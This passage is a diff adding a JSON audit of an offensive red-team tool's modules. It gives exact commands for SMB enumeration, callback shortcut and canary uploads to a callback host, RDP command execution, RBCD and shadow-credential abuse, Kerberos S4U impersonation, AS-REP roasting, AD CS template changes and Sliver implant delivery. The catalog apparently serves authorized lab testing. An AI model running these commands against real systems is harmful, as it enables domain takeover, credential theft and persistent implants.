@@ -1,0 +1,2512 @@
+{
+  "audit_version": 1,
+  "source_repo": "/home/p3ta/dev/01-projects/killshot",
+  "official_nxc_wiki": "/home/p3ta/boxes/blackriver/tmp-netexec-wiki",
+  "module_count": 60,
+  "action_command_count": 90,
+  "modules": [
+    {
+      "module": "inventory",
+      "description": "Read-only host identity, OS, network, and privilege inventory.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M inventory execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M inventory execute",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "smb-shares",
+      "description": "Enumerate SMB shares through Killshot's authenticated NetExec transport.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M smb-shares execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb TARGET -u USER -p PASS [-d DOMAIN] -M smb-shares execute",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "smb-sessions",
+      "description": "Enumerate visible SMB and logged-on user sessions through Killshot.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M smb-sessions execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb TARGET -u USER [-p PASS|-k] [-d DOMAIN] -M smb-sessions execute",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "smb-spider",
+      "description": "Recursively list an accessible SMB share through Killshot.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "share"
+      ],
+      "optional_set_keys": [
+        "depth",
+        "folder",
+        "content",
+        "regex"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M smb-spider execute --set share=Public"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb TARGET -u USER -p PASS [-d DOMAIN] -M smb-spider execute --set share=NAME [--set depth=5]",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "smb-dir",
+      "description": "List a directory in an accessible SMB share through Killshot.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "share"
+      ],
+      "optional_set_keys": [
+        "folder"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M smb-dir execute --set share=Public"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb TARGET -u USER -p PASS [-d DOMAIN] -M smb-dir execute --set share=NAME [--set folder=PATH]",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "smb-get",
+      "description": "Download one authorized lab file from an SMB share through Killshot.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "share",
+        "remote",
+        "local"
+      ],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M smb-get execute --set share=Public --set remote='docs\\\\readme.txt' --set local='./readme.txt'"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb TARGET -u USER -p PASS [-d DOMAIN] -M smb-get execute --set share=NAME --set remote=PATH --set local=PATH",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "smb-script-canary",
+      "description": "Generate and upload a uniquely named benign HTTP callback shell-script canary.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "share",
+        "url"
+      ],
+      "optional_set_keys": [
+        "name"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M smb-script-canary execute --set share=Public --set url=http://192.0.2.20/canary"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb TARGET -u USER -p PASS -d DOMAIN -M smb-script-canary --set share=NAME --set url=http://HOST/file [--set name=canary.sh]",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "omits the required execute action token"
+      ]
+    },
+    {
+      "module": "smb-callback-lnk",
+      "description": "Upload a benign one-shot TCP callback shortcut to an authorized writable SMB share.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "share",
+        "callback"
+      ],
+      "optional_set_keys": [
+        "port",
+        "name",
+        "url"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M smb-callback-lnk execute --set share=Public --set callback=192.0.2.20"
+      },
+      "conditional_variant_commands": [
+        "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M smb-callback-lnk execute --set share=Public --set url=http://192.0.2.20/canary --set name=callback-canary"
+      ],
+      "current_usage": "killshot smb TARGET -u USER -p PASS [-d DOMAIN] -M smb-callback-lnk execute --set share=NAME (--set callback=HOST [--set port=4444] | --set url=http://HOST/file) [--set name=callback-canary]",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "smb-put",
+      "description": "Upload one authorized lab file to a writable SMB share through Killshot.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "share",
+        "local",
+        "remote"
+      ],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M smb-put execute --set share=Public --set local='./readme.txt' --set remote='docs\\\\readme.txt'"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb TARGET -u USER -p PASS [-d DOMAIN] -M smb-put execute --set share=NAME --set local=PATH --set remote=PATH",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "smb-delete",
+      "description": "Delete one explicitly named file from an authorized writable SMB share.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "share",
+        "remote"
+      ],
+      "optional_set_keys": [
+        "kdc"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M smb-delete execute --set share=Public --set remote='docs\\\\readme.txt'"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb TARGET -u USER [-p PASS|-k] [-d DOMAIN] -M smb-delete execute --set share=NAME --set remote=PATH [--set kdc=HOST]",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "rdp-shell",
+      "description": "Launch an authorized RDP alternate shell through Killshot/FreeRDP.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "endpoint",
+        "drive",
+        "auth_only"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M rdp-shell execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb TARGET -u USER [-p PASS|-k] [-d DOMAIN] -M rdp-shell execute [--set endpoint=HOST:PORT] [--set drive=PATH] [--set auth_only=true]",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "rdp-exec",
+      "description": "Launch a specified authorized command as an RDP alternate shell.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "command"
+      ],
+      "optional_set_keys": [
+        "drive"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' --local-auth -M rdp-exec execute --set command='whoami /all'"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb TARGET -u USER -p PASS --local-auth -M rdp-exec execute --set command='powershell.exe -File C:\\Tools\\collect.ps1' [--set drive=PATH]",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "ldap-users",
+      "description": "Enumerate domain users through Killshot's authenticated LDAP transport.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M ldap-users execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb DC -u USER -p PASS [-d DOMAIN] -M ldap-users execute",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "ldap-module",
+      "description": "Run a named low-privilege NetExec LDAP module through Killshot.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "name"
+      ],
+      "optional_set_keys": [
+        "options"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M ldap-module execute --set name=whoami"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb DC -u USER -p PASS [-d DOMAIN] -M ldap-module execute --set name=whoami [--set options='KEY=value']",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "bloodhound-collect",
+      "description": "Collect AD graph data client-side through Killshot/BloodHound.py.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "dc",
+        "out"
+      ],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M bloodhound-collect execute --set dc=dc01.lab.example --set out='./loot'"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb DC -u USER -p PASS -d DOMAIN -M bloodhound-collect execute --set dc=FQDN --set out=DIR",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "ad-writable",
+      "description": "Enumerate writable AD objects through Killshot/BloodyAD.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "host",
+        "kdc",
+        "keytab"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M ad-writable execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb DC -u USER -p PASS -d DOMAIN -M ad-writable execute",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "ad-profile",
+      "description": "One-shot comprehensive read-only AD object profile through Killshot/BloodyAD.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "target"
+      ],
+      "optional_set_keys": [
+        "host",
+        "kdc",
+        "keytab",
+        "attrs"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M ad-profile execute --set target=svc_web"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb DC -u USER -p PASS -d DOMAIN -M ad-profile --set target=NAME [--set host=DC_FQDN --set kdc=IP]",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "ad-trusts",
+      "description": "Discover and profile all trusted-domain objects in the current AD domain.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "host",
+        "kdc",
+        "keytab"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M ad-trusts execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb DC -u USER -p PASS -d DOMAIN -M ad-trusts",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "ad-object",
+      "description": "Read, set, or delete selected AD object attributes through Killshot/BloodyAD.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "target"
+      ],
+      "optional_set_keys": [
+        "mode",
+        "attrs",
+        "attr",
+        "value",
+        "otype",
+        "direct",
+        "host",
+        "kdc",
+        "keytab"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M ad-object execute --set target=svc_web"
+      },
+      "conditional_variant_commands": [
+        "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M ad-object execute --set target=svc_web --set mode=read",
+        "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M ad-object execute --set target=svc_web --set mode=children --set otype=user --set direct=true",
+        "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M ad-object execute --set target=svc_web --set mode=set --set attr=description --set value='authorized lab test'",
+        "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M ad-object execute --set target=svc_web --set mode=delete --set attr=description"
+      ],
+      "current_usage": "killshot smb DC -u USER -p PASS -d DOMAIN -M ad-object execute --set target=NAME [--set mode=read|set|delete --set attrs=ATTRS --set attr=ATTR --set value=VALUE]",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "catalog advertises mode read|set|delete but execution also supports children; conditional keys are not represented accurately"
+      ]
+    },
+    {
+      "module": "ad-rbcd",
+      "description": "Add or remove an authorized RBCD delegation through Killshot/BloodyAD.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "mode",
+        "target",
+        "service"
+      ],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M ad-rbcd execute --set mode=add --set target=svc_web --set service=KILLSHOT$"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb DC -u USER -p PASS -d DOMAIN -M ad-rbcd execute --set mode=add|remove --set target=COMPUTER --set service=ACCOUNT",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "ad-shadow",
+      "description": "Add a shadow credential to an authorized AD object through Killshot/BloodyAD.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "target",
+        "out"
+      ],
+      "optional_set_keys": [
+        "mode"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M ad-shadow execute --set target=svc_web --set out='./loot'"
+      },
+      "conditional_variant_commands": [
+        "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M ad-shadow execute --set target=svc_web --set mode=remove"
+      ],
+      "current_usage": "killshot smb DC -u USER -p PASS -d DOMAIN -M ad-shadow execute --set target=ACCOUNT --set out=DIR",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "catalog only shows add form; remove is also valid and does not require out"
+      ]
+    },
+    {
+      "module": "ad-badsuccessor",
+      "description": "Create an authorized dMSA successor in a delegated OU.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "dmsa",
+        "target",
+        "ou"
+      ],
+      "optional_set_keys": [
+        "mode",
+        "prepatch",
+        "kdc",
+        "keytab"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M ad-badsuccessor execute --set dmsa=ksdmsa --set target=svc_web --set ou='OU=Lab,DC=LAB,DC=EXAMPLE'"
+      },
+      "conditional_variant_commands": [
+        "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M ad-badsuccessor execute --set dmsa=ksdmsa --set mode=remove"
+      ],
+      "current_usage": "killshot smb DC -u USER -p PASS -d DOMAIN -M ad-badsuccessor execute --set dmsa=NAME --set target=DN --set ou=OU_DN",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "catalog only shows add form; remove is also valid and only requires dmsa"
+      ]
+    },
+    {
+      "module": "kerberos-s4u",
+      "description": "Request an S4U service ticket through Killshot/Impacket.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "spn",
+        "impersonate",
+        "out"
+      ],
+      "optional_set_keys": [
+        "dmsa"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M kerberos-s4u execute --set spn=cifs/server.lab.example --set impersonate=administrator --set out='./loot'"
+      },
+      "conditional_variant_commands": [
+        "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M kerberos-s4u execute --set impersonate=administrator --set out='./loot' --set dmsa=true"
+      ],
+      "current_usage": "killshot smb DC -u SERVICE -p PASS -d DOMAIN -M kerberos-s4u execute --set spn=SPN --set impersonate=USER --set out=DIR",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "catalog omits the dmsa=true variant where spn is not required"
+      ]
+    },
+    {
+      "module": "kerberos-asrep",
+      "description": "Request AS-REP roast material through Killshot/Impacket.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "users",
+        "out"
+      ],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M kerberos-asrep execute --set users='./users.txt' --set out='./loot'"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb DC -u USER -p PASS -d DOMAIN -M kerberos-asrep execute --set users=FILE --set out=FILE",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "smb-tasklist",
+      "description": "Enumerate remote processes through authenticated SMB RPC.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "filter"
+      ],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M smb-tasklist execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb TARGET -u USER -p PASS -M smb-tasklist execute [--set filter=NAME]",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "mssql-query",
+      "description": "Run an authorized SQL query through Killshot's authenticated MSSQL transport.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "query"
+      ],
+      "exact_commands": {
+        "execute": "killshot mssql 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M mssql-query execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot mssql TARGET -u USER -p PASS [-d DOMAIN] -M mssql-query execute --set query='SELECT @@VERSION'",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+        "catalog marks query as required, but execution defaults to SELECT @@VERSION"
+      ]
+    },
+    {
+      "module": "adcs-request",
+      "description": "Request an AD CS certificate through Killshot/Certipy.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "ca",
+        "ca_host",
+        "ca_ip",
+        "template",
+        "upn",
+        "out"
+      ],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M adcs-request execute --set ca=LAB-CA --set ca_host=ca01.lab.example --set ca_ip=192.0.2.11 --set template=User --set upn=labuser@lab.example --set out='./loot'"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb DC -u USER -p PASS -d DOMAIN -M adcs-request execute --set ca=CA --set ca_host=HOST --set ca_ip=IP --set template=TEMPLATE --set upn=UPN --set out=FILE",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "adcs-auth",
+      "description": "Authenticate an AD CS PFX through Killshot/Certipy.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "pfx"
+      ],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M adcs-auth execute --set pfx='./labuser.pfx'"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot smb DC -u USER -p PASS -d DOMAIN -M adcs-auth execute --set pfx=FILE",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "adcs-template",
+      "description": "Back up, configure, or restore an AD CS template through Killshot/Certipy.",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [
+        "template",
+        "mode",
+        "file"
+      ],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M adcs-template execute --set template=User --set mode=save --set file='./template.json'"
+      },
+      "conditional_variant_commands": [
+        "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M adcs-template execute --set template=User --set mode=save --set file='./template.json'",
+        "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M adcs-template execute --set template=User --set mode=write-default --set file='./template.json'",
+        "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -d LAB.EXAMPLE -M adcs-template execute --set template=User --set mode=restore --set file='./template.json'"
+      ],
+      "current_usage": "killshot smb DC -u USER -p PASS -d DOMAIN -M adcs-template execute --set template=NAME --set mode=save|write-default|restore --set file=PATH",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "canary",
+      "description": "Benign transfer/execution canary with a unique verification token.",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "callback",
+        "port"
+      ],
+      "exact_commands": {
+        "generate": "killshot generate -M canary",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M canary execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M canary [generate|execute] [--set callback=IP --set port=PORT]",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "sliver",
+      "description": "Generate/cache a Sliver mTLS implant and optionally deliver it.",
+      "valid_actions": [
+        "generate",
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [],
+      "exact_commands": {
+        "generate": "killshot generate -M sliver",
+        "execute": "killshot smb 192.0.2.10 -u labuser -p 'ExamplePassword1!' -M sliver execute"
+      },
+      "conditional_variant_commands": [],
+      "current_usage": "killshot <ssh|winrm|smb> <target> -u USER -p PASS -M sliver [generate|execute] [--lhost IP] [--lport 443]",
+      "invalid_current_example": [
+        "contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+      ]
+    },
+    {
+      "module": "lab-setup",
+      "description": "Configure an intentionally vulnerable Windows credential/WinRM lab fixture (WinRM exposed to the lab network).",
+      "valid_actions": [
+        "execute"
+      ],
+      "required_global_flags": {
+        "generate": [],
+        "execute": [
+          "protocol",
+          "target",
+          "-u/--username",
+          "one authentication method (-p/-H/-k/--key-file)"
+        ]
+      },
+      "required_set_keys": [],
+      "optional_set_keys": [
+        "user",
+        "user_password",
